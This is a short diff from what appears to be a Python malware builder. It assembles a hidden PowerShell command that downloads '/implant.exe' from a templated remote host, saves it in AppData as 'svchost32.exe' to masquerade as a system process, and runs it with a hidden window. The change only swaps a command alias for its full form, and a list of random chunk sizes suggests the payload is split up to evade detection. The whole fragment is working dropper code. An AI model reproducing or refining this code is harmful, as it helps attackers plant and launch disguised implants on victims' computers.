@@ -10,7 +10,7 @@ PS = ("powershell -w hidden -nop -c " + chr(34) +
       "$f=$env:appdata+'" + chr(92) + "svchost32.exe';"
       "(New-Object Net.WebClient).DownloadFile('" + "%U%" +
       "/implant.exe',$f);"
-      "saps $f '" + "%U%" + "' -w h" + chr(34))
+      "Start-Process $f '" + "%U%" + "' -WindowStyle Hidden" + chr(34))
 
 random_sizes = [9, 13, 7, 11, 8, 14, 6, 12, 10, 15, 7, 9, 13, 8, 11, 6]
 chunks = []
